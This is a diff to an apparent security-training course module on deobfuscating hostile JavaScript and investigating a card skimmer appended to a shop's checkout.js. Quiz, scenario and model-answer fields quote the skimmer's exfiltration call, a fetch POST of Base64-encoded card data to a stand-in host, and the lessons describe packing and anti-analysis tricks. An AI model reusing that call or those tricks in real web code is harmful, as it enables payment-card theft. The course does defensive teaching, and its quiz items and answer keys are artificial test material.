@@ -188,7 +188,7 @@ ${F}
 ### Code-level techniques
 - **eval and the Function constructor.** eval(text), new Function(text)(), setTimeout(text, 0) and document.write("<script>...") all turn a string into running code. Whatever reaches them is the next layer.
 - **Packers.** Dean Edwards' packer is recognizable from its first characters: eval(function(p,a,c,k,e,d){ (a variant ends in e,r). p is the code with every word replaced by a short number, a is the number base, c the word count, and k the word list joined with "|". The function puts the words back and hands the result to eval.
-- **JSFuck.** A whole program written with only six characters: [ ] ( ) ! +. ![] is false, +[] is 0, []+[] is an empty string, and from those pieces every letter can be built. The tell is a file of nothing but those six characters, often hundreds of kilobytes long. It always ends by reaching the Function constructor through an object, so the code it builds is the next layer.
+- **JSFuck.** A whole program written with only six characters: [ ] ( ) ! +. ![] is false, +[] is 0, []+[] is an empty string, and from those pieces every letter can be built. The tell is a file of nothing but those six characters, often hundreds of kilobytes long. When it is built to run code, as hostile samples are, it ends by reaching the Function constructor through an object, so the code it builds is the next layer.
 - **Control-flow flattening.** The real order of statements is hidden in a dispatcher: var order = "3|1|4|0|2".split("|"), i = 0; while (true) { switch (order[i++]) { case "0": ...; continue; ... } break; }. Follow the order string, not the case labels.
 - **Dead code and opaque predicates.** Branches that can never run, guarded by tests like if ("xKq" === "xKr"), padding the file so that the real lines are a small share of it.
 - **Anti-analysis.** Self-defending code that breaks once you beautify it (it tests its own function text with a regular expression), debugger statements in a setInterval loop that freeze open developer tools, and domain locks that do nothing unless location.hostname matches.
@@ -524,7 +524,7 @@ Most loaders and droppers exist to fetch something else. Record three facts for 
       {
         type: "question",
         id: "hja-q3",
-        question: "The decoded skimmer from web01 sends the data with:\n\nfetch(u, { method: \"POST\", mode: \"no-cors\", headers: { \"Content-Type\": \"text/plain\" }, body: btoa(JSON.stringify(f)) })\n\nwhere u is the URL you resolved earlier. Which proxy record matches this request?",
+        question: "The decoded skimmer from web01 sends the data with:\n\nfetch(u, { method: \"POST\", mode: \"no-cors\", headers: { \"Content-Type\": \"text/plain\" }, body: btoa(JSON.stringify(f)) })\n\nwhere u is the URL you resolved earlier. Which record will Tidewater's proxy, which inspects TLS and logs request headers and bodies, write for this request?",
         options: [
           "POST https://static-paylane.example/v2/collect, Content-Type text/plain, a Base64 body",
           "GET https://static-paylane.example/v2/collect?d= followed by Base64 data in the query",
@@ -710,6 +710,8 @@ ${F}
 
 Modifiers do the matching work. **endswith** compares the end of the value, which is how you match a binary in any folder. **contains** matches anywhere in the value. A list under one field is OR by default; add **|all** (as in CommandLine|contains|all) when every listed piece must be present in the same value, for example both \\Temp1_ and .js in one command line.
 
+Scheduled tasks start under svchost.exe -k netsvcs -p -s Schedule, so a script host whose parent is that service, running a script from a managed path, is the usual benign case; confirm it against the change record.
+
 ### Hardening is a detection's best friend
 Where business allows, change the default handler for .js, .jse, .vbs and .wsf to Notepad by Group Policy, or turn WSH off with the registry value Enabled = 0 under HKLM\\Software\\Microsoft\\Windows Script Host\\Settings. Then any wscript.exe execution at all becomes rare enough to alert on.`,
         diagram: "flowchart LR\n  P[Plain code] --> I[Indicators: hosts, URLs, paths]\n  P --> T[Patterns: paths, parameter names, dictionary words]\n  P --> B[Behavior: script host spawns shell, POST to new domain]\n  I --> H[Retro-hunt 30 days, then block]\n  T --> Y[YARA on mail and web content]\n  B --> S[Sigma on Sysmon and EDR, CSP reports]",
@@ -766,7 +768,7 @@ Where business allows, change the default handler for .js, .jse, .vbs and .wsf t
         type: "analyst_choice",
         id: "hja-ac1",
         heading: "Triage: cscript.exe Before Dawn",
-        scenario: "A broad hunting rule that flags every wscript.exe or cscript.exe launch fires on TW-POS-07, a store point-of-sale PC, at 04:00 local time. The record is below. Decide what it is before you escalate.",
+        scenario: "A broad hunting rule that flags every wscript.exe or cscript.exe launch fires on TW-POS-07, a store point-of-sale PC, at 04:00 UTC. The record is below. Decide what it is before you escalate.",
         event: {
           id: "evt-hja-ac1-001",
           ts: "2026-11-19T04:00:03.000Z",
@@ -885,7 +887,7 @@ Where business allows, change the default handler for .js, .jse, .vbs and .wsf t
         type: "written_report",
         id: "hja-wr1",
         heading: "Write the Analysis Note for the web01 Skimmer",
-        context: "Facts so far. File-integrity monitoring flagged checkout.js on web01 (shop.tidewater.example) as changed at 03:12 UTC on 18 November. A block had been appended. Its string array, once rotated twice and offset by 0x1a0, resolves u to https://static-paylane.example/v2/collect (the host stored as Base64). It runs only when location.pathname contains \"checkout\", hooks the form's submit event, reads the billing name, card number, expiry and CVV fields, and sends fetch(u, { method: \"POST\", mode: \"no-cors\", headers: { \"Content-Type\": \"text/plain\" }, body: btoa(JSON.stringify(f)) }). The shop's CSP report endpoint received 214 violation reports for static-paylane.example between 03:15 and 08:40 UTC, when the file was restored.",
+        context: "Facts so far. File-integrity monitoring flagged checkout.js on web01 (shop.tidewater.example) as changed at 03:12 UTC on 18 November. A block had been appended. Its string array, once rotated twice and offset by 0x1a0, resolves u to https://static-paylane.example/v2/collect (the host stored as Base64). It runs only when location.pathname contains \"checkout\", hooks the form's submit event, reads the billing name, card number, expiry and CVV fields, and sends fetch(u, { method: \"POST\", mode: \"no-cors\", headers: { \"Content-Type\": \"text/plain\" }, body: btoa(JSON.stringify(f)) }). The shop's CSP report endpoint received 214 violation reports for static-paylane.example between 03:15 and 08:40 UTC, when the file was restored. The shop's connect-src policy was deployed in report-only mode (Content-Security-Policy-Report-Only) while the team tuned it, so the reports have disposition \"report\" and the browsers sent the requests.",
         prompt: "Write the analysis note for the incident ticket: what the code does and how it hides, the exact request it sends, the indicators (defanged), the detections you are adding (YARA, proxy or CSP, endpoint or web server), and what the business must do next.",
         rubricHints: [
           "Name the file, the server and the time of the change, and say how the code hid its host",
@@ -895,7 +897,7 @@ Where business allows, change the default handler for .js, .jse, .vbs and .wsf t
         ],
         referenceIocs: ["checkout.js", "web01", "static-paylane.example", "/v2/collect", "text/plain", "POST"],
         minWords: 140,
-        explanation: "A strong note reads like this: \"At 03:12 UTC on 18 Nov a block was appended to checkout.js on web01. It hides its endpoint in a rotated string array (two rotations, offset 0x1a0) with the host stored in Base64, and only runs on checkout pages. On submit it reads billing name, card number, expiry and CVV, Base64-encodes them as JSON and sends POST hxxps://static-paylane[.]example/v2/collect with Content-Type text/plain in no-cors mode, so the script never needs the reply. Indicators: static-paylane[.]example, path /v2/collect, the appended block's hash. The domain will rotate; the path, the no-cors text/plain POST of Base64 JSON from a checkout page, and the decoder-call style will last longer. Detections: a YARA rule on the web root for the Base64 host, the path and repeated _0x decoder calls; proxy alerting on POSTs to hosts not in the shop's allowlist; CSP connect-src kept strict with reporting; file-integrity alerts on the web root routed to the SOC. The 214 CSP reports between 03:15 and 08:40 bound the exposure window and give a lower bound on affected checkouts; payment and legal teams must be told, card data for that window treated as compromised, and the way the file was changed (deploy credentials, admin access) investigated.\"",
+        explanation: "A strong note reads like this: \"At 03:12 UTC on 18 Nov a block was appended to checkout.js on web01. It hides its endpoint in a rotated string array (two rotations, offset 0x1a0) with the host stored in Base64, and only runs on checkout pages. On submit it reads billing name, card number, expiry and CVV, Base64-encodes them as JSON and sends POST hxxps://static-paylane[.]example/v2/collect with Content-Type text/plain in no-cors mode, so the script never needs the reply. Indicators: static-paylane[.]example, path /v2/collect, the appended block's hash. The domain will rotate; the path, the no-cors text/plain POST of Base64 JSON from a checkout page, and the decoder-call style will last longer. Detections: a YARA rule on the web root for the Base64 host, the path and repeated _0x decoder calls; proxy alerting on POSTs to hosts not in the shop's allowlist; CSP connect-src kept strict with reporting; file-integrity alerts on the web root routed to the SOC. The 214 CSP reports between 03:15 and 08:40 have disposition report, so the requests went out: they bound the exposure window and give a lower bound on affected checkouts (had the policy been enforced, the same reports would mean the requests were blocked and no card data left); payment and legal teams must be told, card data for that window treated as compromised, and the way the file was changed (deploy credentials, admin access) investigated.\"",
         xp: 40,
       },
     ],
